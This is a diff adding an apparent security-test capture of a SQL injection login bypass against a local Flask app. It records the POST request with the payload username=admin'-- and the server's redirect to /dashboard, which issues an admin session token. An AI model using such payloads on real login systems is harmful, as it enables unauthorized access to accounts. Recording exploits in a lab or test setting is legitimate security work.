@@ -1,0 +1,29 @@
+======================================================================
+pair-01_sqli_login_bypass
+======================================================================
+
+--- REQUEST ---
+POST /login HTTP/1.1
+Host: 127.0.0.1:5000
+Connection: close
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 35
+
+username=admin'--&password=anything
+
+--- RESPONSE ---
+HTTP/1.1 302 FOUND
+Server: Werkzeug/3.1.9 Python/3.13.18
+Date: Sun, 29 Nov 2026 12:08:09 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 207
+Location: /dashboard
+Set-Cookie: session_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsInVzZXJuYW1lIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4iLCJpYXQiOjE3OTU5NTQwODl9.5idsXAxoAiOHmLG2nUQ5Sb0mYe1un7IBZRe1rlXMjY0; Path=/; SameSite=Lax
+Connection: close
+
+<!doctype html>
+<html lang=en>
+<title>Redirecting...</title>
+<h1>Redirecting...</h1>
+<p>You should be redirected automatically to the target URL: <a href="/dashboard">/dashboard</a>. If not, click the link.
+
